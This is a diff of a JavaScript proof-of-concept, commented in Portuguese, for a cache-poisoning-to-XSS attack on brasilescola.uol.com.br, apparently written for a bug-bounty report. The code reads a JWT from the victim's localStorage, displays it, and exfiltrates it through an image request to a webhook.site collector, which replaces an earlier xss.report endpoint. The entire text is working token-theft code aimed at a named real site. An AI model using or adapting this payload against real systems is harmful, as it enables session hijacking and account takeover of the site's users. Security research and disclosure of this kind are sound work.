@@ -1,8 +1,8 @@
 /* PoC - cache poisoning XFH -> XSS (brasilescola.uol.com.br)
    Executado como modulo cross-origin a partir do host envenenado.
    1) banner visivel com o JWT lido do localStorage
-   2) alert() com o token (prova interativa para o triager)
-   3) envia o token ao coletor (xss.report) */
+   2) alert() com o token (prova interativa)
+   3) envia o token ao coletor (webhook.site) */
 (function () {
   var token = '';
   try {
@@ -23,11 +23,10 @@
     alert('XSS em ' + location.origin + '\n\nJWT (' + token.length + ' chars):\n' + token);
   }, 300);
 
-  // 3) exfiltracao
+  // 3) exfiltracao para o webhook.site
   var img = new Image();
-  img.src = 'https://xss.report/c/d4rf?token=' + encodeURIComponent(token) + '&r=' + Math.random();
-
-  var s = document.createElement('script');
-  s.src = 'https://xss.report/c/d4rf';
-  document.head.appendChild(s);
+  img.src = 'https://webhook.site/e20543b7-33af-44e4-8180-683ae1e85cd2?token=' +
+    encodeURIComponent(token) +
+    '&origin=' + encodeURIComponent(location.origin) +
+    '&r=' + Math.random();
 })();
